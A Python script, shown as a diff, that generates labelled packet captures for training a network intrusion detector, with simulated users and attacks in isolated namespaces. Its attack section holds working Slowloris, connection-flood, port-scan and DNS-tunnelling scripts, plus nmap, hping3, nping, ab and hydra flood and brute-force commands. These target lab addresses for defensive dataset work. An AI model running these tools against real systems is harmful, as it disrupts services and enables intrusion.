@@ -1,0 +1,484 @@
+"""Record one labelled session of real traffic between isolated network namespaces.
+
+    client (normal users) --+
+                            +-- gateway (this container; tcpdump) -- server
+    attacker ---------------+
+
+Every host has many addresses, on IPv4 and IPv6. A flow's label comes from *who sent it and which
+tool was running*, as recorded in the session manifest. It never comes from how the traffic looks.
+Addresses and ports are never model features.
+
+Each session varies delay, jitter, loss, page sizes, tool speeds and the mix of activity. Some
+tools are used only in ``test`` sessions, so the test measures unseen tools and not just unseen flows.
+"""
+import concurrent.futures as cf
+import json
+import os
+import random
+import signal
+import socket
+import subprocess
+import sys
+import threading
+import time
+
+OUT = "/out"
+CLIENTS4 = [f"10.71.0.{n}" for n in range(10, 30)]
+CLIENTS6 = [f"fd71::{n}" for n in range(10, 30)]
+ATTACK4 = [f"10.72.0.{n}" for n in range(10, 40)]
+ATTACK6 = [f"fd72::{n}" for n in range(10, 40)]
+SERVERS4 = [f"10.73.0.{n}" for n in range(10, 40)]
+SERVERS6 = [f"fd73::{n}" for n in range(10, 40)]
+DEAD4, DEAD6 = "10.73.0.200", "fd73::200"
+NETS = {"client": ("gwc", "10.71.0", "fd71:", CLIENTS4, CLIENTS6),
+        "attacker": ("gwa", "10.72.0", "fd72:", ATTACK4, ATTACK6),
+        "server": ("gws", "10.73.0", "fd73:", SERVERS4, SERVERS6)}
+
+# name -> (label, held out: only ever used in test sessions)
+ATTACKS = {
+    "nmap_syn": ("PORTSCAN", False), "nmap_connect": ("PORTSCAN", False), "nmap_udp": ("PORTSCAN", False),
+    "nmap_slow": ("PORTSCAN", False), "hping_syn_flood": ("DOS", False), "hping_udp_flood": ("DOS", False),
+    "ab_http_flood": ("DOS", False), "hydra_ssh": ("BRUTEFORCE", False), "dns_tunnel_b32": ("DNS_TUNNEL", False),
+    "py_random_scan": ("PORTSCAN", True), "nping_syn_flood": ("DOS", True), "slowloris": ("DOS", True),
+    "py_conn_flood": ("DOS", True), "ssh_client_bruteforce": ("BRUTEFORCE", True),
+    "dns_tunnel_hex": ("DNS_TUNNEL", True),
+}
+
+
+def sh(cmd, check=True):
+    r = subprocess.run(cmd, shell=True, capture_output=True, text=True)
+    if check and r.returncode:
+        raise RuntimeError(f"{cmd}\n{r.stderr.strip()}")
+    return r
+
+
+def ns(name, args, timeout=60, **kw):
+    """Run a command in a namespace. Returns (exit code or None on timeout, stdout)."""
+    p = subprocess.Popen(["ip", "netns", "exec", name, *args], stdout=subprocess.PIPE,
+                         stderr=subprocess.DEVNULL, text=True, start_new_session=True, **kw)
+    try:
+        out, _ = p.communicate(timeout=timeout)
+        return p.returncode, out
+    except subprocess.TimeoutExpired:
+        os.killpg(p.pid, signal.SIGKILL)
+        p.communicate()
+        return None, ""
+
+
+def network(rng):
+    net = {}
+    sh("ip link set lo up")
+    for name, (dev, v4, v6, ips4, ips6) in NETS.items():
+        sh(f"ip netns add {name} && ip link add {dev} type veth peer name eth0 netns {name}")
+        sh(f"ip addr add {v4}.1/24 dev {dev} && ip -6 addr add {v6}:1/64 dev {dev} nodad && ip link set {dev} up")
+        # segmentation offload would show packets larger than any real network carries
+        for d in (f"ethtool -K {dev} tso off gso off gro off",):
+            sh(d, check=False)
+        cmds = ["link set lo up", "link set eth0 up"]
+        cmds += [f"addr add {a}/24 dev eth0" for a in ips4] + [f"-6 addr add {a}/64 dev eth0 nodad" for a in ips6]
+        # Some tools cannot choose a source address. Fix the default one, so labels are certain.
+        cmds += [f"route add default via {v4}.1 src {ips4[0]}", f"-6 route add default via {v6}:1 src {ips6[0]}"]
+        sh(" && ".join(f"ip -n {name} {c}" for c in cmds))
+        for d in (f"ip link set dev {dev} gso_max_size 1514 gso_max_segs 1",
+                  f"ip -n {name} link set dev eth0 gso_max_size 1514 gso_max_segs 1"):
+            sh(d, check=False)
+    for name, dev in (("client", "gwc"), ("attacker", "gwa"), ("server", "gws")):
+        # the same range for users and attackers, so delay and loss cannot give away the label
+        delay, loss = round(rng.choice([0, rng.uniform(0.2, 5), rng.uniform(5, 60)]), 2), round(rng.uniform(0, 0.8), 2)
+        jitter = round(delay * rng.uniform(0, 0.25), 2)
+        net[name] = {"delay_ms": delay, "jitter_ms": jitter, "loss_pct": loss}
+        if delay or loss:
+            r = sh(f"tc qdisc add dev {dev} root netem limit 20000 delay {delay}ms {jitter}ms loss {loss}%", check=False)
+            net[name]["applied"] = r.returncode == 0
+    return net
+
+
+SMALL = r"""
+import socket, sys, threading, time
+def tcp(f, a, port, mode):
+    s = socket.socket(f, socket.SOCK_STREAM); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    if f == socket.AF_INET6: s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_V6ONLY, 1)
+    s.bind((a, port)); s.listen(512)
+    while True:
+        c, _ = s.accept(); threading.Thread(target=talk, args=(c, mode), daemon=True).start()
+def talk(c, mode):
+    try:
+        c.settimeout(20)
+        if mode == 'greet': c.sendall(b'ok')          # sends and closes, like a status port
+        else:
+            while (d := c.recv(4096)): c.sendall(d * 2)
+    except OSError: pass
+    finally: c.close()
+def udp(f, a, port):
+    s = socket.socket(f, socket.SOCK_DGRAM)
+    if f == socket.AF_INET6: s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_V6ONLY, 1)
+    s.bind((a, port))
+    while True:
+        d, p = s.recvfrom(2048); s.sendto(d, p)
+for f, a in ((socket.AF_INET, '0.0.0.0'), (socket.AF_INET6, '::')):
+    for port, mode in ((5432, 'echo'), (6379, 'echo'), (9000, 'greet'), (8080, 'echo')):
+        threading.Thread(target=tcp, args=(f, a, port, mode), daemon=True).start()
+    threading.Thread(target=udp, args=(f, a, 123), daemon=True).start()
+time.sleep(9999)
+"""
+
+
+def services(rng):
+    os.makedirs("/srv/www", exist_ok=True)
+    for name, size in (("s", rng.randint(200, 2000)), ("m", rng.randint(8_000, 60_000)),
+                       ("l", rng.randint(300_000, 1_500_000)), ("x", rng.randint(3_000_000, 8_000_000))):
+        with open(f"/srv/www/{name}", "wb") as f:
+            f.write(os.urandom(size))
+    sh("openssl req -x509 -newkey rsa:2048 -nodes -keyout /srv/k.pem -out /srv/c.pem -days 2 -subj /CN=lab.test")
+    with open("/srv/nginx.conf", "w") as f:
+        f.write("""worker_processes 2; error_log /dev/null; pid /tmp/nginx.pid; user root;
+events { worker_connections 2000; } http { access_log off; client_max_body_size 20m;
+server { listen 80 backlog=1024; listen [::]:80 backlog=1024; listen 443 ssl; listen [::]:443 ssl;
+ssl_certificate /srv/c.pem; ssl_certificate_key /srv/k.pem; root /srv/www;
+location /up { return 200 "ok"; } } }""")
+    with open("/srv/dns.conf", "w") as f:
+        f.write("no-resolv\nno-hosts\nno-daemon\n"
+                "cache-size=2000\nuser=root\naddress=/lab.test/10.73.0.10\naddress=/lab.test/fd73::10\n"
+                "address=/tunnel.example/10.73.0.11\n")
+    sh("ssh-keygen -A && ssh-keygen -q -t ed25519 -N '' -f /srv/id && mkdir -p /root/.ssh /run/sshd && "
+       "cp /srv/id.pub /root/.ssh/authorized_keys && chmod 700 /root/.ssh && chmod 600 /root/.ssh/authorized_keys")
+    # a random password that is never stored, so every guess fails
+    sh("useradd -m -p \"$(openssl passwd -6 $(openssl rand -hex 16))\" labuser")
+    with open("/srv/sshd.conf", "w") as f:
+        f.write("Port 22\nPermitRootLogin prohibit-password\nPasswordAuthentication yes\nUsePAM no\n"
+                "MaxStartups 200:30:400\nUseDNS no\nPidFile none\nPerSourcePenalties no\n")
+    if ns("server", ["/usr/sbin/sshd", "-t", "-f", "/srv/sshd.conf"])[0] != 0:     # older OpenSSH
+        sh("sed -i /PerSourcePenalties/d /srv/sshd.conf")
+    cmds = [["nginx", "-c", "/srv/nginx.conf", "-g", "daemon off;"],
+            ["/usr/sbin/sshd", "-D", "-f", "/srv/sshd.conf"],
+            ["dnsmasq", "-C", "/srv/dns.conf"],
+            ["python", "-c", SMALL], ["iperf3", "-s"]]
+    procs = [subprocess.Popen(["ip", "netns", "exec", "server", *c], stdout=subprocess.DEVNULL,
+                              stderr=subprocess.DEVNULL) for c in cmds]
+    deadline = time.time() + 20
+    checks = [["curl", "-sf", "-m2", "http://10.73.0.10/up"], ["curl", "-skf", "-m2", "https://[fd73::10]/up"],
+              ["dig", "+short", "+time=1", "+tries=1", "@10.73.0.10", "a.lab.test"],
+              ["dig", "+short", "+time=1", "+tries=1", "@fd73::10", "a.lab.test", "AAAA"],
+              ["python", "-c", "import socket;socket.create_connection(('fd73::10',22),2).recv(5)"],
+              ["python", "-c", "import socket;socket.create_connection(('10.73.0.10',5432),2)"]]
+    for c in checks:
+        while True:
+            code, out = ns("client", c)
+            if code == 0 and (c[0] != "dig" or out.strip()):
+                break
+            if time.time() > deadline or any(p.poll() is not None for p in procs):
+                raise RuntimeError(f"service check failed: {c}; exits {[p.poll() for p in procs]}")
+            time.sleep(0.3)
+    return procs
+
+
+# ---------------------------------------------------------------- normal activity
+class User(threading.Thread):
+    """One person or application. Mixes activities until the session ends."""
+
+    def __init__(self, i, seed, stop, log):
+        super().__init__(daemon=True)
+        self.rng, self.stop, self.log = random.Random(seed), stop, log
+        v6 = i % 2 == 1
+        self.ip = (CLIENTS6 if v6 else CLIENTS4)[i % 20]
+        self.servers = SERVERS6 if v6 else SERVERS4
+        self.dead, self.v6 = (DEAD6 if v6 else DEAD4), v6
+
+    def url(self, scheme, path):
+        h = self.rng.choice(self.servers)
+        return f"{scheme}://[{h}]/{path}" if self.v6 else f"{scheme}://{h}/{path}"
+
+    def curl(self, *args, timeout=20):
+        return ns("client", ["curl", "-sk", "--interface", self.ip, "-o", "/dev/null", "-m", "15", *args], timeout)[0]
+
+    def py(self, code, *args, timeout=25):
+        return ns("client", ["python", "-c", code, self.ip, *map(str, args)], timeout)[0]
+
+    def browse(self):
+        urls = [u for _ in range(self.rng.randint(4, 30))
+                for u in ("-o", "/dev/null", self.url(self.rng.choice(["http", "https", "https"]),
+                                                      self.rng.choice("ssmmml")))]
+        return self.curl("--parallel", "--parallel-max", str(self.rng.randint(4, 20)), *urls)
+
+    def page(self):
+        return self.curl(self.url(self.rng.choice(["http", "https"]), self.rng.choice("sm")))
+
+    def download(self):
+        return self.curl("--limit-rate", f"{self.rng.randint(800, 6000)}k", self.url("https", "x"))
+
+    def upload(self):
+        return self.curl("-X", "POST", "--data-binary", f"@/srv/www/{self.rng.choice('ml')}", self.url("http", "up"))
+
+    def dns(self):
+        code = 0
+        for _ in range(self.rng.randint(1, 12)):
+            name = f"{self.rng.choice(['www', 'mail', 'api', 'cdn', 'img'])}{self.rng.randint(1, 40)}.lab.test"
+            code = ns("client", ["dig", "+short", "+time=2", "+tries=1", "-b", self.ip, f"@{self.servers[0]}", name,
+                                 self.rng.choice(["A", "AAAA"])])[0]
+        return code
+
+    def ping(self):
+        return ns("client", ["ping", "-c", "3", "-i", "0.3", "-W", "1", "-I", self.ip, self.servers[1]])[0]
+
+    def ssh(self):
+        cmd = self.rng.choice(["uptime", "ls -la /etc", "sleep 2; date", "head -c 200000 /dev/urandom | base64"])
+        return ns("client", ["ssh", "-i", "/srv/id", "-b", self.ip, "-o", "StrictHostKeyChecking=no", "-o",
+                             "UserKnownHostsFile=/dev/null", "-o", "ConnectTimeout=8", f"root@{self.servers[2]}", cmd],
+                  stdin=subprocess.DEVNULL)[0]
+
+    POOL = """
+import random, socket, sys, time
+ip, port, n, gap, *hosts = sys.argv[1:]
+for i in range(int(n)):
+    s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.settimeout(5); s.bind((ip, 0))
+    try:
+        s.connect((random.choice(hosts), int(port)))
+        if port == '9000': s.recv(10)
+        for _ in range(0 if port == '9000' else random.randint(1, 8)):
+            s.sendall(b'q' * random.randint(10, 900)); s.recv(4096)
+    except OSError: pass
+    finally: s.close()
+    time.sleep(float(gap) * random.random())
+"""
+
+    def pool(self):
+        """Application and database clients that reconnect often, sometimes very fast."""
+        return self.py(self.POOL, self.rng.choice([5432, 6379, 8080]), self.rng.randint(3, 30),
+                       self.rng.choice([0, 0.05, 0.5]), *self.servers[:4])
+
+    def health(self):
+        """Short status checks: connect, read two bytes, close. v1.2.0 misclassified all of these."""
+        return self.py(self.POOL, 9000, self.rng.randint(3, 25), self.rng.choice([0, 0.2, 1]), *self.servers[:10])
+
+    def ntp(self):
+        return self.py("""
+import socket, sys, time
+ip, host = sys.argv[1:]
+s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(1); s.bind((ip, 0))
+for _ in range(4):
+    try: s.sendto(b'\\x1b' + b'\\0' * 47, (host, 123)); s.recv(100)
+    except OSError: pass
+    time.sleep(1)""", self.servers[0])
+
+    def failures(self):
+        """Ordinary mistakes: a closed port or a host that is down, sometimes retried."""
+        return self.py("""
+import random, socket, sys, time
+ip, up, down = sys.argv[1:]
+for _ in range(random.randint(1, 4)):
+    s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.settimeout(1.2); s.bind((ip, 0))
+    try: s.connect(random.choice([(up, 8443), (up, 3000), (down, 443)]))
+    except OSError: pass
+    finally: s.close()
+    time.sleep(random.random())""", self.servers[3], self.dead)
+
+    def media(self):
+        return ns("client", ["iperf3", "-c", self.servers[4], "-B", self.ip, "-t", "4", "-b",
+                             f"{self.rng.randint(1, 8)}M", *self.rng.choice([[], ["-u"], ["-u", "-R"]])], 15)[0]
+
+    def quic(self):
+        return self.py(QUIC_CLIENT, self.servers[5])
+
+    MIX = (("browse", 6), ("page", 5), ("download", 1), ("upload", 2), ("dns", 5), ("ping", 1), ("ssh", 2), ("pool", 4),
+           ("health", 4), ("ntp", 1), ("failures", 2), ("media", 1), ("quic", 1))
+
+    def run(self):
+        names, weights = zip(*self.MIX)
+        weights = [w * self.rng.uniform(0.3, 2) for w in weights]
+        while not self.stop.is_set():
+            kind = self.rng.choices(names, weights)[0]
+            try:
+                code = getattr(self, kind)()
+            except Exception as e:
+                code = type(e).__name__
+            self.log.append((kind, code))
+            self.stop.wait(self.rng.expovariate(1 / 1.2))
+
+
+QUIC_SERVER = """
+import asyncio
+from aioquic.asyncio import serve
+from aioquic.quic.configuration import QuicConfiguration
+c = QuicConfiguration(is_client=False, alpn_protocols=['lab']); c.load_cert_chain('/srv/c.pem', '/srv/k.pem')
+def handler(r, w):
+    async def go():
+        n = int((await r.read(16)).decode() or 1); w.write(b'q' * min(n, 400000)); w.write_eof()
+    asyncio.ensure_future(go())
+async def main():
+    await serve('::', 443, configuration=c, stream_handler=handler); await asyncio.Event().wait()
+asyncio.run(main())
+"""
+QUIC_CLIENT = """
+import asyncio, random, ssl, sys
+from aioquic.asyncio import connect
+from aioquic.quic.configuration import QuicConfiguration
+ip, host = sys.argv[1:]
+async def main():
+    c = QuicConfiguration(is_client=True, alpn_protocols=['lab'], verify_mode=ssl.CERT_NONE)
+    async with connect(host, 443, configuration=c) as q:
+        r, w = await q.create_stream(); w.write(str(random.randint(2000, 300000)).encode()); w.write_eof()
+        assert len(await asyncio.wait_for(r.read(), 10)) > 0
+asyncio.run(asyncio.wait_for(main(), 15))
+"""
+
+
+# ---------------------------------------------------------------- attacks
+CONNECT_SCAN = """
+import random, socket, sys, time
+ip, dst, n = sys.argv[1:]
+for port in random.sample(range(1, 20000), int(n)):
+    s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.settimeout(0.25); s.bind((ip, 0))
+    try: s.connect((dst, port))
+    except OSError: pass
+    finally: s.close()
+    time.sleep(random.random() * 0.1)
+"""
+SLOWLORIS = """
+import socket, sys, time
+ip, dst, n = sys.argv[1:]; held = []
+for _ in range(int(n)):
+    try:
+        s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.settimeout(2); s.bind((ip, 0))
+        s.connect((dst, 80)); s.sendall(b'GET /s HTTP/1.1\\r\\nHost: lab\\r\\n'); held.append(s)
+    except OSError: pass
+for i in range(8):
+    time.sleep(1.5)
+    for s in held:
+        try: s.sendall(b'X-a: %d\\r\\n' % i)
+        except OSError: pass
+"""
+CONN_FLOOD = """
+import concurrent.futures as cf, socket, sys
+ip, dst, n = sys.argv[1:]
+def one(_):
+    s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.settimeout(2)
+    try: s.bind((ip, 0)); s.connect((dst, 80)); s.sendall(b'GET /s HTTP/1.0\\r\\n\\r\\n'); s.recv(4096)
+    except OSError: pass
+    finally: s.close()
+with cf.ThreadPoolExecutor(30) as ex: list(ex.map(one, range(int(n))))
+"""
+TUNNEL = """
+import base64, os, random, socket, struct, sys, time
+ip, dst, n, enc = sys.argv[1:]
+s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(0.5)
+for i in range(int(n)):
+    raw = os.urandom(random.randint(20, 32))
+    data = raw.hex() if enc == 'hex' else base64.b32encode(raw).decode().rstrip('=').lower()
+    labels = [data[j:j + 50] for j in range(0, len(data), 50)] + ['tunnel', 'example']
+    q = os.urandom(2) + b'\\x01\\x00\\x00\\x01' + b'\\0' * 6
+    q += b''.join(bytes([len(x)]) + x.encode() for x in labels) + b'\\0' + struct.pack('>HH', 16 if i % 2 else 1, 1)
+    if i % 5 == 0:                       # many clients use a new port for each query
+        s.close(); s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM)
+        s.settimeout(0.5); s.bind((ip, 0))
+    try: s.sendto(q, (dst, 53)); s.recv(2048)
+    except OSError: pass
+    time.sleep(random.random() * 0.15)
+"""
+
+
+def attack(name, ip, rng):
+    v6 = ":" in ip
+    dst = rng.choice(SERVERS6 if v6 else SERVERS4)
+    six = ["-6"] if v6 else []
+    n = rng.randint
+    words = "/tmp/words"
+    nm = ["nmap", *six, "-n", "-Pn", "-e", "eth0", "-S", ip, "--max-retries", "1"]
+    cmds = {
+        "nmap_syn": [*nm, "-sS", f"-T{n(3, 5)}", "-p", f"1-{n(100, 600)}", dst],
+        # connect scans use the system's sockets, so -S has no effect
+        "nmap_connect": ["nmap", *six, "-n", "-Pn", "--max-retries", "1", "-sT", "-T4", "-p", f"1-{n(100, 400)}", dst],
+        "nmap_udp": [*nm, "-sU", "-T4", "-p", f"1-{n(40, 120)}", "--host-timeout", "25s", dst],
+        "nmap_slow": [*nm, "-sS", "--scan-delay", f"{n(500, 1000)}ms", "-p", f"1000-{1000 + n(20, 35)}", dst],
+        "hping_syn_flood": ["hping3", "-q", "-n", "-S", "-a", ip, "-p", "80", "-i", f"u{n(1000, 5000)}", "-c",
+                            str(n(800, 2500)), dst],
+        "hping_udp_flood": ["hping3", "-q", "-n", "--udp", "-a", ip, "-p", str(n(2000, 9000)), "-d", str(n(20, 1200)),
+                            "-i", f"u{n(1000, 5000)}", "-c", str(n(800, 2500)), dst],
+        "ab_http_flood": ["ab", "-q", "-B", ip, "-n", str(n(800, 2500)), "-c", str(n(10, 60)), "-s", "5",
+                          f"http://[{dst}]/s" if v6 else f"http://{dst}/s"],
+        "hydra_ssh": ["hydra", *six, "-l", "labuser", "-P", words, "-t", str(n(2, 6)), "-I",
+                      f"ssh://[{dst}]" if v6 else f"ssh://{dst}"],
+        "dns_tunnel_b32": ["python", "-c", TUNNEL, ip, SERVERS6[0] if v6 else SERVERS4[0], str(n(150, 350)), "b32"],
+        "py_random_scan": ["python", "-c", CONNECT_SCAN, ip, dst, str(n(60, 200))],
+        "nping_syn_flood": ["nping", *six, "--tcp", "--flags", "syn", "-S", ip, "-p", "443", "-H", "-N", "--rate",
+                            str(n(150, 500)), "-c", str(n(600, 1500)), "-g", "rand", dst],
+        "slowloris": ["python", "-c", SLOWLORIS, ip, dst, str(n(60, 200))],
+        "py_conn_flood": ["python", "-c", CONN_FLOOD, ip, dst, str(n(600, 1500))],
+        "ssh_client_bruteforce": ["sh", "-c", "for i in $(seq 1 %d); do ssh -b %s -o StrictHostKeyChecking=no -o "
+                                  "UserKnownHostsFile=/dev/null -o BatchMode=yes -o PubkeyAuthentication=no -o "
+                                  "ConnectTimeout=4 user$i@%s true </dev/null; done; true" % (n(20, 40), ip, dst)],
+        "dns_tunnel_hex": ["python", "-c", TUNNEL, ip, SERVERS6[0] if v6 else SERVERS4[0], str(n(150, 350)), "hex"],
+    }
+    return dst, cmds[name]
+
+
+# Tools that cannot choose a source address, or have no IPv6 support
+IPV4_ONLY = {"hping_syn_flood", "hping_udp_flood", "nping_syn_flood"}
+PRIMARY_SOURCE = {"nmap_connect", "hydra_ssh"}
+
+
+def main():
+    sid, split, seed, seconds = sys.argv[1], sys.argv[2], int(sys.argv[3]), int(sys.argv[4])
+    chosen = sys.argv[5].split(",")
+    for a in chosen:
+        if ATTACKS[a][1] and split != "test":
+            raise SystemExit(f"{a} is held out for test sessions")
+    rng = random.Random(seed)
+    net = network(rng)
+    services(rng)
+    quic = subprocess.Popen(["ip", "netns", "exec", "server", "python", "-c", QUIC_SERVER],
+                            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    with open("/tmp/words", "w") as f:
+        f.write("\n".join(f"wrong-{rng.random()}" for _ in range(rng.randint(25, 60))))
+    pcap = f"{OUT}/{sid}.pcap"
+    # the same capture settings as live monitoring, on the server side of the gateway
+    dump = subprocess.Popen(["tcpdump", "-i", "gws", "-n", "-s", "256", "-U", "-Z", "root", "-B", "16384", "-w", pcap],
+                            stderr=subprocess.PIPE, text=True)
+    time.sleep(1.5)
+    stop, log = threading.Event(), []
+    users = [User(i, seed * 1000 + i, stop, log) for i in range(rng.randint(6, 12))]
+    started = time.time()
+    for u in users:
+        u.start()
+    time.sleep(3)                       # some normal traffic before the first attack
+    used4, used6 = iter(ATTACK4[1:]), iter(ATTACK6[1:])
+    runs = []
+
+    def launch(i, name):
+        wait = i * max(1, (seconds - 25) / max(1, len(chosen))) + rng.random() * 2
+        time.sleep(wait)
+        v6 = name not in IPV4_ONLY and (seed + i) % 2 == 1
+        # tools that cannot set their source always use the first address, so it is theirs alone
+        ip = ((ATTACK6 if v6 else ATTACK4)[0] if name in PRIMARY_SOURCE else next(used6 if v6 else used4))
+        dst, cmd = attack(name, ip, rng)
+        t0 = time.time()
+        code, _ = ns("attacker", cmd, timeout=40)
+        runs.append({"tool": name, "label": ATTACKS[name][0], "held_out": ATTACKS[name][1], "src_ip": ip,
+                     "dst_ip": dst, "start": t0, "end": time.time(), "exit": code})
+
+    with cf.ThreadPoolExecutor(max(1, len(chosen))) as ex:
+        list(ex.map(lambda a: launch(*a), enumerate(chosen)))
+    time.sleep(max(0, seconds - (time.time() - started)))
+    stop.set()
+    for u in users:
+        u.join(timeout=30)
+    time.sleep(2)
+    dump.send_signal(signal.SIGINT)
+    stats = dump.communicate(timeout=10)[1]
+    quic.kill()
+    activity = {}
+    for kind, code in log:
+        ok, bad = activity.get(kind, (0, 0))
+        activity[kind] = (ok + (code == 0), bad + (code != 0))
+    manifest = {"session": sid, "split": split, "seed": seed, "seconds": seconds, "network": net,
+                "benign_sources": CLIENTS4 + CLIENTS6, "attack_sources": ATTACK4 + ATTACK6, "attacks": runs,
+                "benign_activity_ok_failed": activity,
+                "tcpdump": [x.strip() for x in stats.splitlines() if "packets" in x]}
+    with open(f"{OUT}/{sid}.json", "w") as f:
+        json.dump(manifest, f, indent=1)
+    print(json.dumps({"session": sid, "bytes": os.path.getsize(pcap), "attacks": {r["tool"]: r["exit"] for r in runs},
+                      "activity": activity, "tcpdump": manifest["tcpdump"], "net": net}))
+
+
+if __name__ == "__main__":
+    socket.setdefaulttimeout(10)
+    main()
